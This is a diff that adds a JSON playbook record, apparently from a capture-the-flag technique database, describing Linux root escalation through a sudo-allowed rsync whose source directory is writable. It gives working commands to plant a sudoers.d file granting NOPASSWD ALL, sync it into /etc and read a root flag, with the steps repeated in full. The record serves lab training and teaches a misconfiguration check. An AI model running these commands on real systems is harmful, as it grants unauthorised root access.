@@ -1,0 +1,340 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-sudo-rsync-writable-source-root",
+  "technique_id": "TECH-D8B9341239AA6D64",
+  "name": "Sudo rsync writable source to root",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "privilege_escalation",
+  "platform": "ModelForge host / generic Debian",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Linux",
+    "sudo",
+    "rsync"
+  ],
+  "description": "A sudoers rule allows a low-privileged user to run rsync from a writable source directory into a root-owned destination such as /etc/. Because rsync trusts the source content, dropping a sudoers.d file into the source and running the allowed rsync grants root.",
+  "concept": "Escalate to root through a sudo-allowed rsync whose source directory is writable.",
+  "objective": "Escalate to root through a sudo-allowed rsync whose source directory is writable.",
+  "prerequisites": [],
+  "indicators": [
+    "sudo -l shows NOPASSWD rsync with a fixed source and destination",
+    "source directory is writable by the low-privileged user",
+    "destination is /etc/ or another root-owned config path"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "rsync source contents are trusted; writable source plus root destination is equivalent to root file write.",
+    "Sudo rules with fixed arguments can still be abused through controlled file contents.",
+    "Always check for writable source directories in allowed rsync/cp commands."
+  ],
+  "negative_results": [],
+  "source": {},
+  "source_urls": [],
+  "source_repository": "",
+  "author": "",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Independently reproduced on the ModelForge host: wrote /opt/modelforge/shared-registry/etc/sudoers.d/modelsvc, ran the allowed sudo rsync to /etc/, then sudo -n id returned uid=0(root) and /root/flag3.txt was read.",
+    "evidence": "sudo -n id = uid=0(root); root flag read.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-01T17:42:58.718446+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Independently reproduced on the ModelForge host: wrote /opt/modelforge/shared-registry/etc/sudoers.d/modelsvc, ran the allowed sudo rsync to /etc/, then sudo -n id returned uid=0(root) and /root/flag3.txt was read. sudo -n id = uid=0(root); root flag read.",
+  "when": {
+    "signals": [
+      "sudo -l rsync",
+      "writable rsync source",
+      "rsync to /etc"
+    ],
+    "not_for": [],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "enumerate-sudo",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate sudo rights",
+      "action": "Run sudo -n -l and check whether rsync is allowed with a fixed source/destination.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n -l",
+      "commands": [
+        {
+          "shell": "sudo -n -l",
+          "description": "",
+          "expected": "NOPASSWD rsync rule with a writable source directory."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "NOPASSWD rsync rule with a writable source directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /etc/sudoers.d readability and group memberships.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "plant-sudoers",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Plant a sudoers file in the source",
+      "action": "Create <source>/sudoers.d/<user> containing '<user> ALL=(ALL) NOPASSWD: ALL' with mode 0440.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "mkdir -p SRC/sudoers.d; printf '%s ALL=(ALL) NOPASSWD: ALL\\n' USER > SRC/sudoers.d/USER; chmod 0440 SRC/sudoers.d/USER",
+      "commands": [
+        {
+          "shell": "mkdir -p SRC/sudoers.d; printf '%s ALL=(ALL) NOPASSWD: ALL\\n' USER > SRC/sudoers.d/USER; chmod 0440 SRC/sudoers.d/USER",
+          "description": "",
+          "expected": "The file is ready to be synced to /etc/sudoers.d/."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The file is ready to be synced to /etc/sudoers.d/.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a cron.d or systemd unit if sudoers is not suitable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "run-rsync",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Run the allowed rsync",
+      "action": "Execute the exact sudo rsync command. The destination file is created as root and preserves 0440.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n /usr/bin/rsync -rlptD SRC/ /etc/",
+      "commands": [
+        {
+          "shell": "sudo -n /usr/bin/rsync -rlptD SRC/ /etc/",
+          "description": "",
+          "expected": "rsync completes without error."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "rsync completes without error.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify the destination file exists and has mode 0440.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "root-flag",
+      "order": 4,
+      "phase": "flag_recovery",
+      "title": "Verify root and read the flag",
+      "action": "Run sudo -n id and read the root flag file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n id; sudo -n cat /root/flag3.txt",
+      "commands": [
+        {
+          "shell": "sudo -n id; sudo -n cat /root/flag3.txt",
+          "description": "",
+          "expected": "uid=0(root); root flag recovered."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=0(root); root flag recovered.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If sudoers parsing failed, try a different filename or inspect /etc/sudoers.d.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "enumerate-sudo",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate sudo rights",
+      "action": "Run sudo -n -l and check whether rsync is allowed with a fixed source/destination.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n -l",
+      "commands": [
+        {
+          "shell": "sudo -n -l",
+          "description": "",
+          "expected": "NOPASSWD rsync rule with a writable source directory."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "NOPASSWD rsync rule with a writable source directory.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /etc/sudoers.d readability and group memberships.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "plant-sudoers",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Plant a sudoers file in the source",
+      "action": "Create <source>/sudoers.d/<user> containing '<user> ALL=(ALL) NOPASSWD: ALL' with mode 0440.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "mkdir -p SRC/sudoers.d; printf '%s ALL=(ALL) NOPASSWD: ALL\\n' USER > SRC/sudoers.d/USER; chmod 0440 SRC/sudoers.d/USER",
+      "commands": [
+        {
+          "shell": "mkdir -p SRC/sudoers.d; printf '%s ALL=(ALL) NOPASSWD: ALL\\n' USER > SRC/sudoers.d/USER; chmod 0440 SRC/sudoers.d/USER",
+          "description": "",
+          "expected": "The file is ready to be synced to /etc/sudoers.d/."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The file is ready to be synced to /etc/sudoers.d/.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a cron.d or systemd unit if sudoers is not suitable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "run-rsync",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Run the allowed rsync",
+      "action": "Execute the exact sudo rsync command. The destination file is created as root and preserves 0440.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n /usr/bin/rsync -rlptD SRC/ /etc/",
+      "commands": [
+        {
+          "shell": "sudo -n /usr/bin/rsync -rlptD SRC/ /etc/",
+          "description": "",
+          "expected": "rsync completes without error."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "rsync completes without error.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Verify the destination file exists and has mode 0440.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "root-flag",
+      "order": 4,
+      "phase": "flag_recovery",
+      "title": "Verify root and read the flag",
+      "action": "Run sudo -n id and read the root flag file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "sudo -n id; sudo -n cat /root/flag3.txt",
+      "commands": [
+        {
+          "shell": "sudo -n id; sudo -n cat /root/flag3.txt",
+          "description": "",
+          "expected": "uid=0(root); root flag recovered."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=0(root); root flag recovered.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If sudoers parsing failed, try a different filename or inspect /etc/sudoers.d.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "sudo",
+    "rsync",
+    "sh"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-01T17:42:58.718632+00:00",
+  "updated_at": "2026-12-01T17:43:06.232375+00:00"
+}
